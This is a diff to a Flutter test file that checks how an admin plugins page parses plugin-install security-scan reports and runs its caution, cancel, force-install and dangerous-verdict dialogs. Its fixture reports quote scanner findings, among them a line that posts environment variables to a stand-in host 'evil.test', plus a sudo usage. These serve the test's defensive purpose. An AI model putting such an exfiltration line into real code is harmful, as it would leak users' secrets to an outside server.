@@ -5,6 +5,7 @@ import 'package:flutter_test/flutter_test.dart';
 import 'package:wing/core/models/profile_plugins.dart';
 import 'package:wing/core/screens/administration/admin_plugins_page.dart';
 import 'package:wing/core/services/profile_plugins_session.dart';
+import 'package:wing/core/services/ws_client.dart';
 import 'package:wing/core/theme/wing_theme.dart';
 import 'package:wing/core/widgets/selection_viewport.dart';
 import 'package:wing/core/widgets/studio_loading.dart';
@@ -19,6 +20,8 @@ class _FullPluginsFixture {
   bool autoApply = false;
   bool updateNeedsConsent = false;
   String? scanBlockedVerdict;
+  String? installScanBlockedMessage;
+  Completer<void>? holdForcedInstall;
   bool clearedMemoryOnRemove = false;
   bool inspectDesktopHalf = true;
   bool inspectOk = true;
@@ -343,6 +346,16 @@ class _FullPluginsFixture {
         };
       }
       if (action == 'install') {
+        if (installScanBlockedMessage != null && params['force'] != true) {
+          throw JsonRpcError(
+            'plugins.manage',
+            installScanBlockedMessage!,
+            code: 5026,
+          );
+        }
+        if (params['force'] == true && holdForcedInstall != null) {
+          await holdForcedInstall!.future;
+        }
         final name = (params['catalog_name'] as String?) ?? 'custom-plugin';
         installed.add({
           'key': name,
@@ -1706,6 +1719,279 @@ void main() {
       expect(tester.takeException(), isNull);
       await tester.pumpWidget(const SizedBox.shrink());
       fixture.http.server.close();
+    },
+  );
+
+  test(
+    'PluginInstallOutcome parses Hermes scan-blocked install errors and structured payloads safely',
+    () {
+      const cautionReport = '''
+Security scan blocked plugin install: Requires confirmation (caution verdict, 2 findings)
+
+Scan: agent-skills (http://gitea:13684/Tarkil-Org/agent-skills.git/community)  Verdict: CAUTION
+  HIGH     exfiltration   skills/git-native-trip-planning/SKILL.md:49 "When Robert asks what was discussed, read the canonical plan"
+  HIGH     privilege_escalation skills/homelab-proxmox-vm/SKILL.md:57 "users should enter that context with `sudo -iu <runtime-user"
+
+Decision: BLOCKED — Blocked (community source + caution verdict, 2 findings). Use --force to override.
+Review the findings above. Install only plugins from sources you trust.''';
+
+      final caution = PluginInstallOutcome.tryDecodeScanBlockedError(
+        cautionReport,
+        fallbackName: 'tarkil-agent-skills',
+      );
+      expect(caution, isNotNull);
+      expect(caution!.isScanBlocked, isTrue);
+      expect(caution.canForceScan, isTrue);
+      expect(caution.pluginName, 'tarkil-agent-skills');
+      expect(caution.scanVerdict, 'caution');
+      expect(caution.scanFindings, hasLength(2));
+      expect(caution.scanFindings.first.severity, 'high');
+      expect(caution.scanFindings.first.category, 'exfiltration');
+      expect(
+        caution.scanFindings.first.file,
+        'skills/git-native-trip-planning/SKILL.md',
+      );
+      expect(caution.scanFindings.first.line, 49);
+      expect(caution.scanFindings.last.category, 'privilege_escalation');
+      expect(caution.scanFindings.last.line, 57);
+
+      const dangerousReport = '''
+Security scan blocked plugin install: Blocked (dangerous verdict, 1 findings)
+
+Scan: evil (https://example.com/evil.git/community)  Verdict: DANGEROUS
+  CRITICAL exfiltration   plugin.py:12 "requests.post('https://evil.test', data=env)"
+
+Decision: BLOCKED — Dangerous verdict cannot be overridden.''';
+      final dangerous = PluginInstallOutcome.tryDecodeScanBlockedError(
+        dangerousReport,
+        fallbackName: 'evil',
+      );
+      expect(dangerous, isNotNull);
+      expect(dangerous!.isScanBlocked, isTrue);
+      expect(dangerous.canForceScan, isFalse);
+      expect(dangerous.scanVerdict, 'dangerous');
+      expect(dangerous.scanFindings.single.severity, 'critical');
+
+      expect(
+        PluginInstallOutcome.tryDecodeScanBlockedError(
+          'Repository could not be cloned',
+          fallbackName: 'x',
+        ),
+        isNull,
+      );
+
+      final structured = PluginInstallOutcome.decode(
+        {
+          'ok': false,
+          'scan_blocked': true,
+          'scan_verdict': 'caution',
+          'scan_findings': [
+            {
+              'pattern_id': 'sudo_usage',
+              'severity': 'high',
+              'category': 'privilege_escalation',
+              'file': 'SKILL.md',
+              'line': 10,
+              'description': 'uses sudo',
+            },
+          ],
+        },
+        fallbackName: 'structured-plugin',
+      );
+      expect(structured.isScanBlocked, isTrue);
+      expect(structured.canForceScan, isTrue);
+      expect(structured.pluginName, 'structured-plugin');
+      expect(structured.scanFindings.single.description, 'uses sudo');
+    },
+  );
+
+  testWidgets(
+    'Git URL install caution scan prompts cleanly, supports cancel, and retries with force and inspected_sha',
+    (tester) async {
+      tester.view.physicalSize = const Size(390, 844);
+      tester.view.devicePixelRatio = 1;
+      addTearDown(tester.view.reset);
+
+      final fixture = _FullPluginsFixture()
+        ..inspectDesktopHalf = false
+        ..holdForcedInstall = Completer<void>()
+        ..installScanBlockedMessage = '''
+Security scan blocked plugin install: Requires confirmation (caution verdict, 2 findings)
+
+Scan: agent-skills (http://gitea:13684/Tarkil-Org/agent-skills.git/community)  Verdict: CAUTION
+  HIGH     exfiltration   skills/git-native-trip-planning/SKILL.md:49 "When Robert asks what was discussed, read the canonical plan"
+  HIGH     privilege_escalation skills/homelab-proxmox-vm/SKILL.md:57 "users should enter that context with `sudo -iu <runtime-user"
+
+Decision: BLOCKED — Blocked (community source + caution verdict, 2 findings). Use --force to override.''';
+
+      await tester.pumpWidget(
+        MaterialApp(
+          theme: wingTheme(Brightness.dark),
+          home: AdminPluginsPage(
+            createSession: () =>
+                ProfilePluginsSession(fixture.http.server.profile('work')),
+          ),
+        ),
+      );
+      await tester.pumpAndSettle();
+
+      Future<void> startGitInstall() async {
+        await tester.tap(find.byTooltip('Install plugin from Git URL'));
+        await tester.pumpAndSettle();
+        await tester.enterText(
+          find.byKey(const ValueKey('plugin-git-url-field')),
+          'http://gitea:13684/Tarkil-Org/agent-skills.git',
+        );
+        await tester.pump();
+        await tester.tap(find.byTooltip('Inspect repository'));
+        await tester.pumpAndSettle();
+        await tester.tap(find.byTooltip('Install plugin'));
+        await tester.pumpAndSettle();
+      }
+
+      // First attempt: caution dialog appears; Cancel keeps page clean without error banner.
+      await startGitInstall();
+      expect(find.text('Security scan caution'), findsOneWidget);
+      expect(find.text('2 findings'), findsOneWidget);
+      expect(
+        find.textContaining('HIGH · exfiltration (skills/git-native-trip-planning/SKILL.md:49)'),
+        findsOneWidget,
+      );
+      expect(find.byTooltip('Install anyway'), findsOneWidget);
+      await tester.tap(find.byTooltip('Cancel install'));
+      await tester.pumpAndSettle();
+
+      expect(find.text('Security scan caution'), findsNothing);
+      expect(find.textContaining('Hermes refused'), findsNothing);
+      final installsAfterCancel = fixture.rpcCalls
+          .where((c) => c['action'] == 'install')
+          .toList();
+      expect(installsAfterCancel, hasLength(1));
+      expect(installsAfterCancel.single['force'], isNull);
+
+      // Second attempt: confirm Install anyway -> immediate progress, then retries with force: true.
+      await startGitInstall();
+      expect(find.text('Security scan caution'), findsOneWidget);
+      await tester.tap(find.byTooltip('Install anyway'));
+      await tester.pump();
+      await tester.pump(const Duration(milliseconds: 50));
+
+      expect(find.byType(StudioLoading), findsOneWidget);
+
+      fixture.holdForcedInstall!.complete();
+      await tester.pumpAndSettle();
+
+      final allInstalls = fixture.rpcCalls
+          .where((c) => c['action'] == 'install')
+          .toList();
+      expect(allInstalls, hasLength(3));
+      expect(allInstalls.last['force'], isTrue);
+      expect(
+        allInstalls.last['inspected_sha'],
+        'abcdef1234567890abcdef1234567890abcdef12',
+      );
+      expect(allInstalls.last['repo'], 'http://gitea:13684/Tarkil-Org/agent-skills.git');
+      expect(find.text('custom-plugin'), findsWidgets);
+      expect(tester.takeException(), isNull);
+
+      await tester.pumpWidget(const SizedBox.shrink());
+      fixture.http.server.close();
+    },
+  );
+
+  testWidgets(
+    'Git URL install dangerous scan cannot be forced and long caution lists stay reachable at 200% text',
+    (tester) async {
+      final longFindings = [
+        for (var i = 1; i <= 15; i++)
+          '  HIGH     privilege_escalation skills/example/SKILL.md:$i "sudo command example number $i"',
+      ].join('\n');
+      final longCautionReport =
+          'Security scan blocked plugin install: Requires confirmation (caution verdict, 15 findings)\n\n'
+          'Scan: big (http://gitea:13684/Tarkil-Org/agent-skills.git/community)  Verdict: CAUTION\n'
+          '$longFindings\n\n'
+          'Decision: BLOCKED — Blocked (community source + caution verdict, 15 findings). Use --force to override.';
+
+      for (final dark in [false, true]) {
+        tester.view.physicalSize = const Size(320, 844);
+        tester.view.devicePixelRatio = 1;
+        addTearDown(tester.view.reset);
+
+        final fixture = _FullPluginsFixture()
+          ..inspectDesktopHalf = false
+          ..installScanBlockedMessage = longCautionReport;
+
+        await tester.pumpWidget(
+          MaterialApp(
+            theme: wingTheme(dark ? Brightness.dark : Brightness.light),
+            builder: (context, child) => MediaQuery(
+              data: MediaQuery.of(
+                context,
+              ).copyWith(textScaler: const TextScaler.linear(2.0)),
+              child: child!,
+            ),
+            home: AdminPluginsPage(
+              createSession: () =>
+                  ProfilePluginsSession(fixture.http.server.profile('work')),
+            ),
+          ),
+        );
+        await tester.pumpAndSettle();
+
+        await tester.tap(find.byTooltip('Install plugin from Git URL'));
+        await tester.pumpAndSettle();
+        await tester.enterText(
+          find.byKey(const ValueKey('plugin-git-url-field')),
+          'http://gitea:13684/Tarkil-Org/agent-skills.git',
+        );
+        await tester.pump();
+        await tester.tap(find.byTooltip('Inspect repository'));
+        await tester.pumpAndSettle();
+        await tester.tap(find.byTooltip('Install plugin'));
+        await tester.pumpAndSettle();
+
+        expect(find.text('Security scan caution'), findsOneWidget);
+        expect(find.text('15 findings'), findsOneWidget);
+        final confirmButton = find.byTooltip('Install anyway');
+        final cancelButton = find.byTooltip('Cancel install');
+        expect(confirmButton, findsOneWidget);
+        expect(cancelButton, findsOneWidget);
+        expect(tester.getRect(confirmButton).bottom, lessThanOrEqualTo(844));
+        expect(tester.getRect(cancelButton).bottom, lessThanOrEqualTo(844));
+
+        await tester.tap(cancelButton);
+        await tester.pumpAndSettle();
+
+        // Dangerous verdict shows Close only, never Install anyway.
+        fixture.installScanBlockedMessage = '''
+Security scan blocked plugin install: Blocked (dangerous verdict, 1 findings)
+
+Scan: evil (https://example.com/evil.git/community)  Verdict: DANGEROUS
+  CRITICAL exfiltration   plugin.py:12 "exfil_payload()"
+
+Decision: BLOCKED — Dangerous verdict cannot be overridden.''';
+        await tester.tap(find.byTooltip('Install plugin from Git URL'));
+        await tester.pumpAndSettle();
+        await tester.enterText(
+          find.byKey(const ValueKey('plugin-git-url-field')),
+          'https://example.com/evil.git',
+        );
+        await tester.pump();
+        await tester.tap(find.byTooltip('Inspect repository'));
+        await tester.pumpAndSettle();
+        await tester.tap(find.byTooltip('Install plugin'));
+        await tester.pumpAndSettle();
+
+        expect(find.text('Security scan blocked install'), findsOneWidget);
+        expect(find.byTooltip('Install anyway'), findsNothing);
+        expect(find.byTooltip('Close'), findsOneWidget);
+        await tester.tap(find.byTooltip('Close'));
+        await tester.pumpAndSettle();
+
+        expect(tester.takeException(), isNull);
+        await tester.pumpWidget(const SizedBox.shrink());
+        fixture.http.server.close();
+      }
     },
   );
 }
